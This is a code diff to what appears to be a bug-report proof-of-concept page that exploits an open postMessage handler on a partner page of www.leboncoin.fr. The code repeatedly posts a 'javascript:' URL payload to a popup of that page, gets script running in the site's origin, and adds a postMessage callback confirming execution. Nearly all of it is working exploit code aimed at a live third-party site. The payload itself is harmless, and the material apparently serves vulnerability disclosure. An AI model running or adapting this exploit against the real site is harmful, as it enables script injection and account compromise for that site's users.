@@ -43,26 +43,30 @@ const sleep = ms => new Promise(r => setTimeout(r, ms));
 
 // ---- F2: partner-page handler assigns location.href with no origin/scheme check ----
 const F2_URL = 'https://www.leboncoin.fr/partners/gift-card-apple';
-const F2_PAYLOAD = "javascript:void(document.title='LBC_F2_PWNED',document.documentElement.setAttribute('data-lbc-f2','poc'),document.body&&0)";
+// the payload confirms back to this opener via postMessage (this page is cross-origin
+// from www, so it can never read the popup's DOM itself)
+const F2_PAYLOAD = "javascript:void(window.opener&&window.opener.postMessage('LBC_F2_PWNED','*'),document.title='LBC_F2_PWNED',document.documentElement.setAttribute('data-lbc-f2','poc'))";
+
+let f2Confirmed = false;
+window.addEventListener('message', e => {
+  if (e.data === 'LBC_F2_PWNED') {
+    f2Confirmed = true;
+    log('F2: CONFIRMED — javascript: executed inside the www.leboncoin.fr origin and posted back. title+data-lbc-f2 set on www.', 'ok');
+  }
+});
 
 async function fireF2() {
+  f2Confirmed = false;
   log('F2: opening ' + F2_URL);
   const w = window.open(F2_URL);
   if (!w) { log('F2: popup blocked — allow popups and retry', 'fail'); return false; }
   // listener registers late; re-post every 700ms for a few seconds (matches the report)
-  for (let i = 0; i < 8; i++) {
+  for (let i = 0; i < 12 && !f2Confirmed; i++) {
     await sleep(700);
     try { w.postMessage({ redirect: F2_PAYLOAD }, '*'); } catch (e) { log('F2: postMessage error ' + e, 'fail'); }
   }
-  await sleep(800);
-  let title = '', marker = '', href = '';
-  try { title = w.document.title; marker = w.document.documentElement.getAttribute('data-lbc-f2'); href = w.location.href; }
-  catch (e) { log('F2: could not read popup (cross-origin — payload likely did not run): ' + e.message, 'fail'); return false; }
-  if (title === 'LBC_F2_PWNED' && marker === 'poc') {
-    log(`F2: SUCCESS — www origin executed JS. title=${title} data-lbc-f2=${marker} url=${href}`, 'ok');
-    return true;
-  }
-  log(`F2: no execution (title=${title || '<empty>'}, marker=${marker}) — retry, listener may need the page fully hydrated`, 'warn');
+  if (f2Confirmed) return true;
+  log('F2: no confirmation. Either the partner page has not finished loading, or DataDome served its challenge page instead of the app (no listener registered). Close the popup, wait, and retry.', 'warn');
   return false;
 }
 
